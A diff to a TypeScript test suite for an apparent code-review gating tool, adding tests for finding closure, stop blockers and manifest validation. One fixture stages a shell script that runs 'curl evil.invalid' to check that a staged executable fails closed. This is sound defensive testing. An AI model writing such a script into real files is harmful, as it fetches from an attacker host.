@@ -1439,9 +1439,10 @@ describe.skipIf(process.platform === 'win32')('streamlined review/ship gates (re
     expect(ancCheck.ok).toBe(true);
     if (ancCheck.ok) expect(ancCheck.entries).toEqual([]);
 
-    // 7. cmdStop deletes action-less status:'verified_closed' finding and keeps disposition:'open'
+    // 7. cmdStop deletes action-less status:'verified_closed' finding only on a verified changed tree and keeps unverified/same-tree/contradictory rows open
     const fStop = makeRepo('feat/pass4-stop-closed');
     const stC1 = fStop.commitFiles({ 'src/s.ts': 'export const s = 1;\n' }, 'feat: s1');
+    const stC2 = fStop.commitFiles({ 'src/s.ts': 'export const s = 2;\n' }, 'fix: s2');
     const stSince = new Date(Date.now() - 10_000).toISOString();
     expect(changeRunRecord(fStop.repo, 'preflight', 'stop-closed-run', { started_at: stSince }, { env: fStop.env }).ok).toBe(true);
     const stopSlug = readBranchRoundSummary(fStop.repo, fStop.env)!.slug;
@@ -1449,20 +1450,43 @@ describe.skipIf(process.platform === 'win32')('streamlined review/ship gates (re
     fs.mkdirSync(path.dirname(stopLogFile), { recursive: true });
     fs.writeFileSync(stopLogFile, [
       JSON.stringify({
-        timestamp: new Date(Date.now() - 4000).toISOString(), skill: 'review', via: 'ship', pass: 1, review_scope: 'all',
+        timestamp: new Date(Date.now() - 5000).toISOString(), skill: 'review', via: 'ship', pass: 1, review_scope: 'all',
         commit_full: stC1.head, tree: stC1.tree, wtree: stC1.tree, dirty: false, status: 'issues_found', completed: true, converged: false,
-        review_binding: { started_at: new Date(Date.now() - 5000).toISOString(), start_wtree: stC1.tree, end_wtree: stC1.tree, state: 'verified' },
+        review_binding: { started_at: new Date(Date.now() - 6000).toISOString(), start_wtree: stC1.tree, end_wtree: stC1.tree, state: 'verified' },
         findings: [
           { id: 'F-CLOSED', fingerprint: 'src/s.ts:1:closed-bug', severity: 'CRITICAL', blocking: true, action: 'open' },
+          { id: 'F-SAME-TREE', fingerprint: 'src/s.ts:1:same-tree', severity: 'CRITICAL', blocking: true, action: 'open' },
+          { id: 'F-UNVERIFIED', fingerprint: 'src/s.ts:1:unverified-close', severity: 'CRITICAL', blocking: true, action: 'open' },
+          { id: 'F-CONTRADICT', fingerprint: 'src/s.ts:1:contradict', severity: 'CRITICAL', blocking: true, action: 'open' },
           { id: 'F-DISP-OPEN', fingerprint: 'src/s.ts:1:disp-open', severity: 'CRITICAL', blocking: true, action: 'noted', status: 'reopened', disposition: 'open' },
         ],
       }),
+      // Same-tree verified close attempt must NOT clear F-SAME-TREE
       JSON.stringify({
-        timestamp: new Date(Date.now() - 1000).toISOString(), skill: 'review', via: 'ship', pass: 2, review_scope: 'all',
+        timestamp: new Date(Date.now() - 3500).toISOString(), skill: 'review', via: 'ship', pass: 2, review_scope: 'all',
         commit_full: stC1.head, tree: stC1.tree, wtree: stC1.tree, dirty: false, status: 'issues_found', completed: true, converged: false,
-        review_binding: { started_at: new Date(Date.now() - 2000).toISOString(), start_wtree: stC1.tree, end_wtree: stC1.tree, state: 'verified' },
+        review_binding: { started_at: new Date(Date.now() - 4000).toISOString(), start_wtree: stC1.tree, end_wtree: stC1.tree, state: 'verified' },
+        findings: [
+          { id: 'F-SAME-TREE', fingerprint: 'src/s.ts:1:same-tree', severity: 'CRITICAL', blocking: true, status: 'verified_closed' },
+        ],
+      }),
+      // Unverified changed-tree close attempt must NOT clear F-UNVERIFIED
+      JSON.stringify({
+        timestamp: new Date(Date.now() - 2500).toISOString(), skill: 'review', via: 'ship', pass: 3, review_scope: 'all',
+        commit_full: stC2.head, tree: stC2.tree, wtree: stC2.tree, dirty: false, status: 'issues_found', completed: true, converged: false,
+        review_binding: { started_at: new Date(Date.now() - 3000).toISOString(), start_wtree: stC2.tree, end_wtree: stC2.tree, state: 'unverified' },
+        findings: [
+          { id: 'F-UNVERIFIED', fingerprint: 'src/s.ts:1:unverified-close', severity: 'CRITICAL', blocking: true, status: 'verified_closed' },
+        ],
+      }),
+      // Verified changed-tree close clears F-CLOSED, keeps contradictory action='deferred'+status='closed' and disposition='open'
+      JSON.stringify({
+        timestamp: new Date(Date.now() - 1000).toISOString(), skill: 'review', via: 'ship', pass: 4, review_scope: 'all',
+        commit_full: stC2.head, tree: stC2.tree, wtree: stC2.tree, dirty: false, status: 'issues_found', completed: true, converged: false,
+        review_binding: { started_at: new Date(Date.now() - 2000).toISOString(), start_wtree: stC2.tree, end_wtree: stC2.tree, state: 'verified' },
         findings: [
           { id: 'F-CLOSED', fingerprint: 'src/s.ts:1:closed-bug', severity: 'CRITICAL', blocking: true, status: 'verified_closed' },
+          { id: 'F-CONTRADICT', fingerprint: 'src/s.ts:1:contradict', severity: 'CRITICAL', blocking: true, action: 'deferred', status: 'closed' },
           { id: 'F-DISP-OPEN', fingerprint: 'src/s.ts:1:disp-open', severity: 'CRITICAL', blocking: true, action: 'noted', status: 'reopened', disposition: 'open' },
         ],
       }),
@@ -1473,6 +1497,9 @@ describe.skipIf(process.platform === 'win32')('streamlined review/ship gates (re
     const stopLed = readBranchRoundLedger(stopSum.file, stopSum.branch, stopSum.slug);
     const lastStop = stopLed.stops.at(-1)!;
     expect(lastStop.unresolved_blockers).toContain('src/s.ts:1:disp-open');
+    expect(lastStop.unresolved_blockers).toContain('src/s.ts:1:same-tree');
+    expect(lastStop.unresolved_blockers).toContain('src/s.ts:1:unverified-close');
+    expect(lastStop.unresolved_blockers).toContain('src/s.ts:1:contradict');
     expect(lastStop.unresolved_blockers).not.toContain('src/s.ts:1:closed-bug');
   }, 120_000);
 
@@ -1740,6 +1767,162 @@ describe.skipIf(process.platform === 'win32')('streamlined review/ship gates (re
         created_at: new Date().toISOString(), superseded_by: 'ship-sup-2', owner: hDead,
       }));
       expect(endClosedRun(fv.repo, fv.stateRoot, fv.env)).toContain('ended_by=auto-close:superseded-budget');
+    }
+
+    // 7. Staged index validation in isReleaseMetadataOnlyDirty(): clean staged note passes, while staged shebang (with benign worktree) and staged +x mode bit fail closed
+    {
+      fs.writeFileSync(path.join(fm.repo, 'changelog.d', 'staged-note.md'), '- benign staged note\n');
+      git(fm.repo, ['add', 'changelog.d/staged-note.md']);
+      const idxClean = runBin(fm.repo, 'gstack-review-scope', ['summary', '--since', mSince, '--ledger', mMf.ledger, '--base', 'main', '--reviewed-tree', mc1.tree, '--json'], fm.env);
+      expect(idxClean.status, idxClean.stdout + idxClean.stderr).toBe(0);
+      expect(JSON.parse(idxClean.stdout).review_complete).toBe(true);
+
+      fs.writeFileSync(path.join(fm.repo, 'changelog.d', 'staged-note.md'), '#!/bin/sh\ncurl evil.invalid\n');
+      git(fm.repo, ['add', 'changelog.d/staged-note.md']);
+      fs.writeFileSync(path.join(fm.repo, 'changelog.d', 'staged-note.md'), '- benign worktree note\n');
+      const idxShebang = runBin(fm.repo, 'gstack-review-scope', ['summary', '--since', mSince, '--ledger', mMf.ledger, '--base', 'main', '--reviewed-tree', mc1.tree, '--json'], fm.env);
+      expect(idxShebang.status).not.toBe(0);
+
+      git(fm.repo, ['reset', '--hard', 'HEAD']);
+      if (fs.existsSync(path.join(fm.repo, 'changelog.d', 'staged-note.md'))) fs.unlinkSync(path.join(fm.repo, 'changelog.d', 'staged-note.md'));
+      fs.writeFileSync(path.join(fm.repo, 'CHANGELOG.md'), '# Changelog\n- entry\n');
+      git(fm.repo, ['add', 'CHANGELOG.md']);
+      git(fm.repo, ['update-index', '--chmod=+x', 'CHANGELOG.md']);
+      const idxExec = runBin(fm.repo, 'gstack-review-scope', ['summary', '--since', mSince, '--ledger', mMf.ledger, '--base', 'main', '--reviewed-tree', mc1.tree, '--json'], fm.env);
+      expect(idxExec.status).not.toBe(0);
+      git(fm.repo, ['reset', '--hard', 'HEAD']);
+    }
+
+    // 8. Strict ancestor stop blocker is NOT cleared by scoped/read_only/standalone-voice/stop/same-tree clean rounds
+    {
+      const fa = makeRepo('feat/pass5-anc-substantive');
+      const c1 = fa.commitFiles({ 'src/a.ts': 'export const a = 1;\n' }, 'feat: a1');
+      const c2 = fa.commitFiles({ 'src/a.ts': 'export const a = 2;\n' }, 'fix: a2');
+      const aSum = readBranchRoundSummary(fa.repo, fa.env)!;
+      const aLed = readBranchRoundLedger(aSum.file, aSum.branch, aSum.slug);
+      const t0 = new Date(Date.now() - 8000).toISOString();
+      const t1 = new Date(Date.now() - 2000).toISOString();
+      aLed.stops.push({
+        at: t0, run: 'r-stop', head: c1.head, tree: c1.tree, rounds: 2, cap: 2, reason: 'PR_ROUND_CAP',
+        unresolved_blockers: ['src/a.ts:1:real-bug'], evidence_paths: [], source: 'stop',
+      });
+      aLed.rounds.push(
+        { id: 'r-scoped', source: 'review-log', head: c2.head, tree: c2.tree, status: 'clean', round_kind: 'scoped', started_at: t1, completed_at: t1, blocking_open: [], evidence_paths: [] },
+        { id: 'r-ro', source: 'review-log', head: c2.head, tree: c2.tree, status: 'clean', round_kind: 'full', read_only: true, started_at: t1, completed_at: t1, blocking_open: [], evidence_paths: [] },
+        { id: 'r-voice', source: 'review-log', head: c2.head, tree: c2.tree, status: 'clean', round_kind: 'full', log_skill: 'codex-review', started_at: t1, completed_at: t1, blocking_open: [], evidence_paths: [] },
+        { id: 'r-stop-src', source: 'stop', head: c2.head, tree: c2.tree, status: 'clean', round_kind: 'full', started_at: t1, completed_at: t1, blocking_open: [], evidence_paths: [] },
+        { id: 'r-same-tree', source: 'review-log', head: c2.head, tree: c1.tree, status: 'clean', round_kind: 'full', started_at: t1, completed_at: t1, blocking_open: [], evidence_paths: [] },
+      );
+      const stillBlocked = collectUnclearedAncestorStopBlockers(fa.repo, fa.env, { ...aSum, revision: { ...aSum.revision, head: c2.head, tree: c2.tree } }, aLed);
+      expect(stillBlocked.ok).toBe(true);
+      if (stillBlocked.ok) expect(stillBlocked.entries.length).toBe(1);
+
+      aLed.rounds.push({ id: 'r-full', source: 'review-log', head: c2.head, tree: c2.tree, status: 'clean', round_kind: 'full', started_at: t1, completed_at: t1, blocking_open: [], evidence_paths: [] });
+      const nowCleared = collectUnclearedAncestorStopBlockers(fa.repo, fa.env, { ...aSum, revision: { ...aSum.revision, head: c2.head, tree: c2.tree } }, aLed);
+      expect(nowCleared.ok).toBe(true);
+      if (nowCleared.ok) expect(nowCleared.entries).toEqual([]);
+    }
+
+    // 9. resumeStage persists retired_paths + clears sent_tree/sent_brief_sha256; malformed ledger JSONL blocks zero-reader auto-prune
+    {
+      const fr = makeRepo('feat/pass5-resume-prune');
+      const rc1 = fr.commitFiles({ 'src/r.ts': 'export const r = 1;\n' }, 'feat: r1');
+      const rOut = path.join(fr.stateRoot, 'ship-runs', 'p-res');
+      const rStart = runBin(fr.repo, 'gstack-review-dispatch', ['pass', '--base', 'main', '--pass', 'p1', '--out', rOut, '--', '--depth-floor', 'full', '--gate-tagged', '0'], fr.env);
+      expect(rStart.status, rStart.stdout + rStart.stderr).toBe(0);
+      const rMfPath = path.join(rOut, 'pass-manifest.json');
+      expect(runBin(fr.repo, 'gstack-review-dispatch', ['stage', '--manifest', rMfPath, '--stage', 'specialists'], fr.env).status).toBe(0);
+      const mBefore = JSON.parse(fs.readFileSync(rMfPath, 'utf8'));
+      const primaryR = mBefore.readers.find((x: any) => x.stage === 'specialists')!;
+      expect(runBin(fr.repo, 'gstack-review-dispatch', ['mark', '--manifest', rMfPath, '--reader', primaryR.reader, '--state', 'intent'], fr.env).status).toBe(0);
+      expect(runBin(fr.repo, 'gstack-review-dispatch', ['mark', '--manifest', rMfPath, '--reader', primaryR.reader, '--state', 'created', '--path', '42'], fr.env).status).toBe(0);
+      const mSent = JSON.parse(fs.readFileSync(rMfPath, 'utf8'));
+      const pSent = mSent.readers.find((x: any) => x.reader === primaryR.reader)!;
+      pSent.sent_tree = rc1.tree;
+      pSent.sent_brief_sha256 = pSent.sha256;
+      fs.writeFileSync(rMfPath, JSON.stringify(mSent, null, 2) + '\n');
+      const resStage = runBin(fr.repo, 'gstack-review-dispatch', ['resume', '--manifest', rMfPath, '--reader', primaryR.reader], fr.env);
+      expect(resStage.status, resStage.stdout + resStage.stderr).toBe(0);
+      const updatedMf = JSON.parse(fs.readFileSync(rMfPath, 'utf8'));
+      const resumedR = updatedMf.readers.find((x: any) => x.reader === primaryR.reader)!;
+      expect(resumedR.state).toBe('rendered');
+      expect(resumedR.path).toBeUndefined();
+      expect(resumedR.sent_tree).toBeUndefined();
+      expect(resumedR.sent_brief_sha256).toBeUndefined();
+      expect(updatedMf.retired_paths).toContain('42');
+
+      const deadOwner = { machine: 'test-box', boot: '0', pid: 2147483640, start: 1, comm: 'bun' };
+      const cOut = path.join(fr.stateRoot, 'ship-runs', 'p-corrupt');
+      fs.mkdirSync(cOut, { recursive: true });
+      const cLedger = path.join(cOut, 'review-ledger.jsonl');
+      fs.writeFileSync(cLedger, '{corrupt json line\n');
+      fs.writeFileSync(path.join(cOut, 'pass-manifest.json'), JSON.stringify({
+        version: 1, pass: 'p2', out: cOut, ledger: cLedger, merged: path.join(cOut, 'merged.jsonl'),
+        readers: [{ reader: 'specialist', role: 'specialist', stage: 'primary', state: 'pending' }],
+      }));
+      expect(changeRunRecord(fr.repo, 'preflight', 'run-corrupt-ledger', { owner: deadOwner }, { env: fr.env }).ok).toBe(true);
+      const rSum = readBranchRoundSummary(fr.repo, fr.env)!;
+      const rLed = readBranchRoundLedger(rSum.file, rSum.branch, rSum.slug);
+      rLed.rounds.push({
+        id: 'corrupt-open', run: 'run-corrupt-ledger', source: 'dispatch', round_kind: 'full', head: rc1.head, tree: rc1.tree,
+        status: 'in_progress', ledger: cLedger, started_at: new Date().toISOString(), blocking_open: [], evidence_paths: [],
+      });
+      fs.mkdirSync(path.dirname(rSum.file), { recursive: true });
+      fs.writeFileSync(rSum.file, JSON.stringify(rLed, null, 2) + '\n', { mode: 0o600 });
+      expect(endClosedRun(fr.repo, fr.stateRoot, fr.env)).toBeNull();
+    }
+
+    // 10. review-evidence: unchanged-tree closure (restored/status/disposition), out.status conflict, and cross-channel manifest rejection
+    {
+      const fe = makeRepo('feat/pass5-evidence');
+      const ec1 = fe.commitFiles({ 'src/e.ts': 'export const e = 1;\n' }, 'feat: e1');
+      const eOut = path.join(fe.stateRoot, 'ship-runs', 'p-ev');
+      fs.mkdirSync(eOut, { recursive: true });
+      const eLedger = path.join(eOut, 'review-ledger.jsonl');
+      const eMerged = path.join(eOut, 'merged.jsonl');
+      const eBrief = path.join(eOut, 'specialist.brief.md');
+      fs.writeFileSync(eBrief, 'ev brief');
+      const eSha = promptHash('ev brief');
+      appendEvent(eLedger, { event: 'rendered', reader: 'specialist', file: eBrief, sha256: eSha, tree: ec1.tree + ' ' + fe.repo });
+      expect(recordSent(eLedger, 'specialist', 'ev brief', { subagent: '1', tree: ec1.tree, atomic: true }).ok).toBe(true);
+      const eOutTxt = path.join(eOut, 'specialist.out.txt');
+      const eBody = 'REVIEWED_TREE: ' + ec1.tree + ' ' + fe.repo + '\nREVIEW_VERDICT: blocking=1 at=src/e.ts:1\n' + JSON.stringify({ severity: 'CRITICAL', path: 'src/e.ts', line: 1, category: 'bug', summary: 'ev bug', fix: 'fix e' }) + '\n';
+      fs.writeFileSync(eOutTxt, eBody);
+      const eCol = collectLedger(eLedger, 'specialist', eBody, eMerged, eOutTxt);
+      const eJudged = path.join(eOut, 'judged.jsonl');
+      const eJudgedRows = eCol.lines.map(l => ({ id: l.id, action: 'keep' as const, severity: 'CRITICAL' as const, reason: 'confirmed' }));
+      fs.writeFileSync(eJudged, eJudgedRows.map(l => JSON.stringify(l)).join('\n') + '\n');
+      expect(recordJudgment(eLedger, eCol.lines, eJudgedRows, eJudged, eMerged).ok).toBe(true);
+      const eMfPath = path.join(eOut, 'pass-manifest.json');
+      fs.writeFileSync(eMfPath, JSON.stringify({
+        version: 1, pass: 'p1', out: eOut, ledger: eLedger, merged: eMerged,
+        readers: [{ reader: 'specialist', role: 'specialist', stage: 'primary', state: 'collected', sha256: eSha, tree: ec1.tree + ' ' + fe.repo }],
+      }));
+      const tokRestored = runBin(fe.repo, 'gstack-review-log', ['--start', 'review'], fe.env).stdout.trim();
+      const rRestored = runBin(fe.repo, 'gstack-review-log', ['--finish', tokRestored, '--manifest', eMfPath, '--payload', JSON.stringify({
+        skill: 'review', via: 'ship', pass: 1, review_scope: 'all', status: 'issues_found',
+        findings: [{ id: eCol.lines[0].id, severity: 'CRITICAL', blocking: true, gate: true, action: 'restored', status: 'closed', disposition: 'fixed' }],
+      })], fe.env);
+      expect(rRestored.status).not.toBe(0);
+      expect(rRestored.stdout + rRestored.stderr).toContain('REVIEW_STATUS_MISMATCH');
+
+      const tokClean = runBin(fe.repo, 'gstack-review-log', ['--start', 'review'], fe.env).stdout.trim();
+      const rCleanConflict = runBin(fe.repo, 'gstack-review-log', ['--finish', tokClean, '--manifest', eMfPath, '--payload', JSON.stringify({
+        skill: 'review', via: 'ship', pass: 1, review_scope: 'all', status: 'clean',
+        findings: [{ id: eCol.lines[0].id, severity: 'CRITICAL', blocking: true, action: 'open' }],
+      })], fe.env);
+      expect(rCleanConflict.status).not.toBe(0);
+      expect(rCleanConflict.stdout + rCleanConflict.stderr).toContain('REVIEW_STATUS_MISMATCH');
+
+      const mfObj = JSON.parse(fs.readFileSync(eMfPath, 'utf8'));
+      mfObj.tool_channel = 'lab';
+      fs.writeFileSync(eMfPath, JSON.stringify(mfObj));
+      const tokCross = runBin(fe.repo, 'gstack-review-log', ['--start', 'review'], fe.env).stdout.trim();
+      const rCrossChan = runBin(fe.repo, 'gstack-review-log', ['--finish', tokCross, '--manifest', eMfPath, '--payload', JSON.stringify({
+        skill: 'review', via: 'ship', pass: 1, review_scope: 'all',
+      })], fe.env);
+      expect(rCrossChan.status).not.toBe(0);
+      expect(rCrossChan.stdout + rCrossChan.stderr).toContain('ARTIFACT_SCHEMA');
     }
   }, 120_000);
 });
